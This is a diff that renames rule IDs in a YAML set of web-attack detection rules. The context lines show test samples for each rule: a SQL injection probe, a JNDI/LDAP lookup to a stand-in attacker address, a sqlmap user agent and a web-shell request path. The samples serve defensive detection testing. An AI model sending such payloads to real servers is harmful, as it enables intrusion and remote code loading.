@@ -3,7 +3,7 @@ defaults:
   sources: [web, fortigate, paloalto]
   event: {category: web, action: web_request, outcome: success, src_ip: 203.0.113.9, host: web-01, source_type: web, http_status: 200, http_method: GET}
 rules:
-  - id: VGT-WEBA-001
+  - id: ORI-WEBA-001
     name: Web attack patterns
     severity: medium
     confidence: 65
@@ -24,7 +24,7 @@ rules:
         - [{url: "/a?id=1 union select 1", repeat: 5, every: 5}]
       quiet:
         - [{url: /products, repeat: 50, every: 1}]
-  - id: VGT-WEBA-002
+  - id: ORI-WEBA-002
     name: Exploit for a known vulnerability
     severity: high
     confidence: 75
@@ -39,7 +39,7 @@ rules:
         - [{url: "/x?a=${jndi:ldap://203.0.113.5/a}"}]
       quiet:
         - [{url: "/x?a=jndi"}]
-  - id: VGT-WEBA-003
+  - id: ORI-WEBA-003
     name: Scanner named in the user agent
     severity: low
     confidence: 70
@@ -55,7 +55,7 @@ rules:
         - [{user_agent: sqlmap/1.8}]
       quiet:
         - [{user_agent: Mozilla/5.0}]
-  - id: VGT-WEBA-004
+  - id: ORI-WEBA-004
     name: Search for hidden pages
     severity: medium
     confidence: 65
@@ -71,7 +71,7 @@ rules:
         - [{http_status: 404, outcome: failure, repeat: 100, every: 1}]
       quiet:
         - [{http_status: 200, repeat: 300, every: 1}]
-  - id: VGT-WEBA-005
+  - id: ORI-WEBA-005
     name: Password guessing on a web page
     severity: medium
     confidence: 60
@@ -86,7 +86,7 @@ rules:
         - [{http_method: POST, http_status: 401, repeat: 30, every: 3}]
       quiet:
         - [{http_method: GET, http_status: 403, repeat: 30, every: 3}]
-  - id: VGT-WEBA-006
+  - id: ORI-WEBA-006
     name: Possible web shell
     severity: critical
     confidence: 70
@@ -101,7 +101,7 @@ rules:
         - [{url: "/uploads/a.php?x=1"}]
       quiet:
         - [{url: "/uploads/a.png"}]
-  - id: VGT-WEBA-007
+  - id: ORI-WEBA-007
     name: Many server errors
     severity: low
     confidence: 50
@@ -117,7 +117,7 @@ rules:
         - [{http_status: 500, outcome: failure, repeat: 200, every: 1}]
       quiet:
         - [{http_status: 404, repeat: 250, every: 1}]
-  - id: VGT-WEBA-008
+  - id: ORI-WEBA-008
     name: Password guessing against a database
     severity: high
     confidence: 70
